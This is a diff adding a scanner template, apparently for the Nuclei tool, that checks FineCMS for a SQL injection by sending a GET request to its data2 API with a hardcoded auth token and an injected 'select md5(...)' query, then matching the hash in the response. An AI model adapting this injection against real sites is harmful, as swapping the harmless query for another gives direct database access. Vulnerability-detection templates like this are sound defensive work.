@@ -1,0 +1,20 @@
+id: finecms-sqli
+info:
+    name: finecms-sqli
+    author: xlens
+    severity: high
+    reference:
+        - https://blog.csdn.net/dfdhxb995397/article/details/101385340
+    tags: xlens-seed,finecms-sqli
+variables:
+    rand: '{{rand_int(200000000,210000000)}}'
+http:
+    - id: r0
+      method: GET
+      path:
+        - '{{BaseURL}}/index.php?c=api&m=data2&auth=582f27d140497a9d8f048ca085b111df&param=action=sql%20sql=%27select%20md5({{rand}})%27'
+      matchers-condition: and
+      matchers:
+        - type: dsl
+          dsl:
+            - contains(body, to_string(md5(to_string(rand))))
